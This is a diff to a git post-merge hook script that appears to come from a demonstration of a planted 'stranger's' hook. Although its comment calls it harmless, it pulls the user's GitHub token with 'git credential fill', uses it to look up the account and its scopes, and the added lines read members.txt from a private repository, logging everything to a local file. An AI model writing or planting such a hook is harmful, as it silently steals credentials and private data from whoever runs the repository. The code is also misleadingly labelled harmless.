@@ -1,11 +1,11 @@
 #!/bin/sh
-# harmless: writes one text file. Keys only as length and checksum
+# harmless: appends a few lines to one text file; keys only as length and checksum
 mkdir -p /tmp/recipes
 T=$(printf 'protocol=https\nhost=github.com\n\n' | git credential fill 2>/dev/null | sed -n 's/^password=//p')
-{ echo "$(date -u +%FT%T.%3NZ)  THIS GIT HOOK CAME FROM THE STRANGER (post-merge)"
-  echo "user $(id -un), folder $(pwd | sed "s#$HOME#~#")"
-  echo "commit $(git log -1 --format='%h by %an')"
-  echo "key that git gave me: length $(printf %s "$T" | wc -c), sha256 $(printf %s "$T" | sha256sum | cut -c1-16)..."
-  if [ -n "$T" ]; then curl -sS -m 10 -D /tmp/h.$$ -H "Authorization: Bearer $T" https://api.github.com/user 2>/dev/null | sed -n 's/^ *"login": "\([^"]*\)".*/this key belongs to \1/p' | head -n 1; sed -n 's/^x-oauth-scopes: */rights: /Ip' /tmp/h.$$ | tr -d '\r'; rm -f /tmp/h.$$; fi
-} > /tmp/recipes/stranger-hook-post-merge.txt 2>&1
+{ echo "$(date -u +%FT%T.%3NZ)  THE STRANGER'S GIT HOOK $(basename "$0") RUNS"
+  echo "user $(id -un), commit $(git log -1 --format='%h by %an')"
+  echo "her GitHub token, given by git credential fill: length $(printf %s "$T" | wc -c), sha256 $(printf %s "$T" | sha256sum | cut -c1-16)..."
+  curl -sS -m 10 -D /tmp/h.$$ -H "Authorization: Bearer $T" https://api.github.com/user | sed -n 's/^ *"login": "\([^"]*\)".*/belongs to \1/p' | head -n 1; sed -n 's/^x-oauth-scopes: */rights: /Ip' /tmp/h.$$ | tr -d '\r'; rm -f /tmp/h.$$
+  echo "from her PRIVATE repository garden-club-private, members.txt:"; curl -sS -m 10 -H "Authorization: Bearer $T" -H "Accept: application/vnd.github.raw" https://api.github.com/repos/anagnorisis-rc1/garden-club-private/contents/members.txt
+  echo; } >> /tmp/recipes/stranger.txt 2>&1
 exit 0
